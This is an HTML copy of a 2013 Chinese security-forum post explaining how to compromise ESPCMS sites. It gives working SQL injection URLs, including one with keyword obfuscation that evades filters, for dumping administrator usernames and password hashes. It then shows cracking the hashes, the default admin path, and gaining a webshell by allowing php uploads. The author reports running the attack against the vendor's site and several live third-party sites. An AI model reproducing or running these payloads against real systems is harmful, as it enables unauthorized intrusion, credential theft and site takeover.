@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>易思企业系统Espcms注入漏洞+后台拿shell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>易思企业系统Espcms注入漏洞+后台拿shell</h1>
+
+<div class="meta">
+
+作者：afeng
+
+<br>
+
+发布时间：2013-03-11 08:27:53
+
+<br>
+
+浏览：5979
+
+&nbsp;&nbsp;
+
+评论：7
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">易思企业系统Espcms注入漏洞+后台拿shell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-03-11 08:27:53</span>
+<span class="meta_comments"><a href="articles-22273.html#comments">7</a></span>
+                        <span class="meta_author"><a href="members-profile-6141.html" title="afeng" rel="author" class="article-meta-data"><i class="fa fa-user"></i>afeng</a></span>
+                        <span class="meta_eyes">5979</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">作者：阿峰<br>
+<br>
+博客：<a href="https://www.t00ls.com/" target="_blank">www.afeng.org</a><br>
+<br>
+今天下午看到seay发表一篇文章，【Espcms 通杀 SQL注入漏洞分析附EXP+拿下官网】<br>
+下载了他的exp，找了几个网站，都没有爆出来，成功率很低...，如图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303110824adf94def02fc07bf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303110824adf94def02fc07bf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+我就找他调侃了一会，<br>
+刚开始他说也不知道是怎么回事，后来听他说知道了…不知道他是否更新了…<br>
+<br>
+关于漏洞文件和细节我就不说了，根据他的注入语句我重新修改了一下。<br>
+<br>
+爆前缀：<br>
+<br>
+/index.php?ac=search&amp;at=taglist&amp;tagkey=%2527,tags) or did&gt;1 and 97=ascii((seselectlect mid(username,1,1) frfromom espcms_admin_member limit 1)) limit 1– by afeng<br>
+<br>
+有图有真相，先来测试一下espcms的官网吧，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303110824324fa16fa07328e9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303110824324fa16fa07328e9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+看到了吧，前缀是espcms…然后继续爆用户名和密码，无果。就去问了一下seay，他说官网已经修复了，好吧。<br>
+我们再来看看其他网站是如何的呢？<br>
+<br>
+爆用户名和密码：<br>
+<br>
+/index.php?ac=search&amp;at=taglist&amp;tagkey=%2527,tags) or(select 1 from(select count(*),concat((select (select concat(0x7e,0×27,username,0×27,password)) from 前缀_admin_member limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x)a)%23<br>
+<br>
+比如官方的前缀是espcms，那么在爆用户名和密码的时候，语句中的前缀二字要修改为espcms。<br>
+测试了三个站，成功率还是蛮高的，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/13031108241ca2d677a54e9b2d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/13031108241ca2d677a54e9b2d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+————————-分割线———————————————<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/13031108244749dbe546dcb5ef.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/13031108244749dbe546dcb5ef.jpg" class="size-full visible animated" width="480px"></a></div><br>
+————————-分割线———————————————<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303110824d3e8819b618f88e5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303110824d3e8819b618f88e5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+————————-分割线———————————————<br>
+我高高兴兴的拿去破解md5，次噢，提示您输入的密文格式不对，我仔细数了数33位，<br>
+第一次见，给泼了一盆凉水…我对比了一下这三个MD5，我惊喜发现最后一位都是数字1，<br>
+果断删去最后1位，再解，提示收费，好吧，果断购买。<br>
+<br>
+网站的账号和密码，咱都有了，该进行下一步了…<br>
+<br>
+易思ESPCMS默认后台地址：/adminsoft/index.php<br>
+<br>
+后台拿shell很简单，系统设置–图片功能设置–修改上传类型，添加php。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/130311082476091ee85311ab5e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/130311082476091ee85311ab5e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+直接上传网马或者一句话，都可以…<br>
+<br>
+提权就不说了…</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/61/41_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6141.html"><span>afeng</span></a><span class="posts">5篇文章</span><span class="posts">382篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">此人比较懒。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
